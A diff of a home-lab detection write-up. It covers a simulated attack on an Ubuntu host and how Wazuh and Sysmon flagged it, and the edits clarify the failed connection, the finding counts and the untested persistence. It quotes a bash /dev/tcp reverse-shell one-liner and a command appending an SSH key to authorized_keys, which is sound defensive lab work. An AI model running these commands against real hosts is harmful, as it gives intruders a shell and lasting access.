@@ -43,7 +43,7 @@ mkdir -p ~/.ssh; cat /tmp/poc-key.pub | tee -a ~/.ssh/authorized_keys
 timeout 5 bash -c 'bash -i >& /dev/tcp/10.0.50.7/4444 0>&1'
 ```
 
-Note: the reverse shell was aimed at 10.0.50.7 (Ubuntu itself) by mistake, so it got "Connection refused". A real attacker aims it at their own machine. The mistake did not matter for detection: Wazuh flags the command, not whether it connected. `/tmp/update.sh` does not exist, so the cron job does nothing.
+Note: the reverse shell was aimed at 10.0.50.7 (Ubuntu itself) by mistake. It got "Connection refused" because nothing was listening on port 4444 there. Aiming it at Kali would have failed too unless a listener was running on Kali. A real attacker starts a listener on their own machine first. This did not matter for detection: Wazuh flags the command, not whether it connected. `/tmp/update.sh` does not exist, so the cron job does nothing.
 
 ![The three attack commands on Ubuntu, ending in "Connection refused"](../screenshots/04-attack.png)
 
@@ -55,11 +55,11 @@ Note: the reverse shell was aimed at 10.0.50.7 (Ubuntu itself) by mistake, so it
 
 ## Detection
 
-All three were detected within about 8 seconds, through Sysmon and the built-in `linux` integration. 10 findings in total (the reverse shell and cron each matched more than one command line).
+All three were detected within about 8 seconds, through Sysmon and the built-in `linux` integration. The attack produced 8 findings (the reverse shell and cron each matched more than one command line). The screenshot shows 10, because 2 others came about four minutes before the attack.
 
 ![The reverse shell, cron and SSH-key findings](../screenshots/04-findings.png)
 
-![The reverse shell finding, with the full command line](../screenshots/04-reverse-detail.png)
+![The reverse shell finding's details: a Sysmon process event on ubuntu](../screenshots/04-reverse-detail.png)
 
 | Field | Value in the finding |
 | --- | --- |
@@ -87,7 +87,7 @@ The cron event is also the starting point for [the custom cron rule](../detectio
 2. Maintain access by adding an SSH public key to `authorized_keys`.
 3. Create persistence using a cron job that runs `/tmp/update.sh` every five minutes.
 
-All three were true positives. The reverse shell itself failed to connect, but the persistence (the SSH key and the cron job) succeeded. The SSH key is the most serious, because it lets the attacker back in even after the password is changed. First response: remove the key from `authorized_keys` and the cron job, then investigate how they got in.
+All three were true positives. The reverse shell itself failed to connect, but the persistence (the SSH key and the cron job) was planted. I did not test it: the key was never used to log in, and the cron job points to a script that does not exist. The SSH key is the most serious, because it could let the attacker back in even after the password is changed. First response: remove the key from `authorized_keys` and the cron job, then investigate how they got in.
 
 ## Gaps
 
